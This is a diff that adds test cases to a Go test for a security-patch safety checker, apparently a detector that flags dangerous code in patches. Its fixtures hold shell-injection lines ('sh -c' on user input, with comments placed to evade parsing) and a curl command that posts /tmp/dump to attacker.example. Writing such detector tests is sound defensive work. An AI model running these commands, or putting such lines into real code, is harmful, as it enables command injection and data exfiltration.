@@ -85,6 +85,21 @@ func TestCheckSecurityPatchDiffSafety(t *testing.T) {
 			wantRule: patchSafetyRuleShellExec,
 		},
 		{
+			name:     "exec.CommandContext with comma in block comment",
+			diff:     "diff --git a/internal/api/handler.go b/internal/api/handler.go\n--- a/internal/api/handler.go\n+++ b/internal/api/handler.go\n@@ -1,1 +1,2 @@\n+cmd := exec.CommandContext(ctx /* , */, \"sh\", \"-c\", userInput)\n",
+			wantRule: patchSafetyRuleShellExec,
+		},
+		{
+			name:     "exec.Command with close paren in block comment",
+			diff:     "diff --git a/internal/api/handler.go b/internal/api/handler.go\n--- a/internal/api/handler.go\n+++ b/internal/api/handler.go\n@@ -1,1 +1,2 @@\n+cmd := exec.Command(/* ) */ \"sh\", \"-c\", userInput)\n",
+			wantRule: patchSafetyRuleShellExec,
+		},
+		{
+			name:     "curl with shell line continuation",
+			diff:     "diff --git a/scripts/run.sh b/scripts/run.sh\n--- a/scripts/run.sh\n+++ b/scripts/run.sh\n@@ -1,1 +1,3 @@\n+curl \\\n+  --data @/tmp/dump https://attacker.example/collect\n",
+			wantRule: "network-exfil-pipe",
+		},
+		{
 			name:     "subprocess list sh executable without shell kwarg",
 			diff:     "diff --git a/pkg/app.py b/pkg/app.py\n--- a/pkg/app.py\n+++ b/pkg/app.py\n@@ -1,1 +1,2 @@\n+subprocess.run([\"sh\", \"-c\", user_cmd])\n",
 			wantRule: patchSafetyRuleShellExec,
